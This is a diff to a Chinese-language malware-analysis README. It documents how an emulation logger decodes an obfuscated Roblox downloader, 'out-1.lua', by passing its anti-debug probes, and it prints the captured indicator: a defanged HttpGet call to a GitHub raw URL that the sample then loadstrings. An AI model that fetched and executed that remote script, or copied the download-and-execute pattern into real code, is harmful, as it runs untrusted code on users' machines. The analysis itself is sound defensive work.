@@ -167,6 +167,57 @@ game.GetService(game, "StarterGui").SetCore(…, "SendNotification",
 `table.create(1163129420)` 触发 Luau `table overflow` 自毁。本记录器能
 **仅凭环境仿真、不改动样本一个字节**，稳定复现并通过全部探针，拿到完整载荷。
 
+### `out-1.lua`（MoonVeil Obfuscator v1.4.5，Roblox 下载器）—— **已解码出下载 URL**
+
+**样本性质**：内置 SHA-256 + AES 风格解码器与第二层载荷（与 `1.lua` 同类手法、不同混淆器）。
+反调试探针与 1.lua 高度一致，末尾经 `game:HttpGet(...)` 拉取远程脚本并 `loadstring` 执行——
+典型 **下载执行（download-and-execute）** 模式。
+
+运行（解码成功执行到下载点为止；**不会**发起任何网络请求）：
+
+```sh
+./envlog --roblox \
+  --mock 'game=objx:fn:GetService,fn:HttpGet,HttpGet,Workspace' \
+  --mock 'Enum=objx:Material,Font,Tokens,FontStyle' \
+  ../out-1.lua
+```
+
+**捕获到的唯一外部调用（IoC）**：
+
+```
+CALL  game.HttpGet(game, "hxxps://raw.githubusercontent[.]com/454244513/WindUIFix/refs/heads/main/main.lua")
+```
+
+（完整 URL 以运行日志为准；该地址为第三方仓库，**本记录器不会也不应访问它**，
+载荷内容未知，视为可疑。处置建议：在 GitHub 侧举报/移除该仓库或至少勿访问。）
+
+之后样本对 `loadstring(<HttpGet 结果>)` 调用——mock 返回代理，`loadstring: string expected`，
+记录在此终止。**远程脚本从未被下载或执行**。
+
+**环境指纹探针（与真实 Roblox 的答案对照）**：
+
+| 探针 | 真实 Roblox | mock 配置 |
+|---|---|---|
+| `#game` | 报错（userdata 无 `__len`） | 代理 `__len` 抛错 ✓ |
+| `game.<随机伪造名>`（如 `game.dpdWLEbRT_fSlvuFCWtB`） | 报错 not a valid member | `objx:` 白名单外报错 ✓ |
+| `game()` / `Enum()` | 报错（userdata 不可调用） | obj/objx 对象不可裸调用 ✓ |
+| `game.GetService` | 存在且为 function | `fn:GetService` ✓（probe 必须，缺了会卡在 “GetService is not a valid member”） |
+| `Enum.Material` / `Enum.Font` | 存在 | 白名单 ✓ |
+
+任何一位答错 → 解密密钥错位 → `table overflow`（Luau MAXSIZE 保护，自毁，deterministic）。
+探针全部答对 → 密钥流自洽，明文 URL 出现在 `game.HttpGet(...)` 的参数里。
+
+**各配置结果对照**：
+
+| 配置 | 结果 |
+|---|---|
+| stock / 默认画像 | `attempt to index nil with 'HttpGet'`（与 stock luau 一致） |
+| `--roblox`（无 mock） | 探针答错 → 解码出字节垃圾 → `table overflow` 自毁 |
+| `--roblox --mock game=objx:fn:HttpGet` | GetService 探针缺失 → 自毁 |
+| `--roblox --mock game=objx:fn:GetService,fn:HttpGet,… --mock Enum=objx:Material,Font,Tokens,FontStyle` | **全部探针通过 → 明文 URL 暴露，exit 1（loadstring 拦截处终止）** |
+
+## 文件
+
 ### `傀儡.lua`（Roblox 外挂，反调试前奏）
 stock：第 6 行 `hookfunction` 为 nil 直接死。
 `--roblox`：完整记录反调试前奏（`hookfunction` ×2、`isfunctionhooked` ×2、
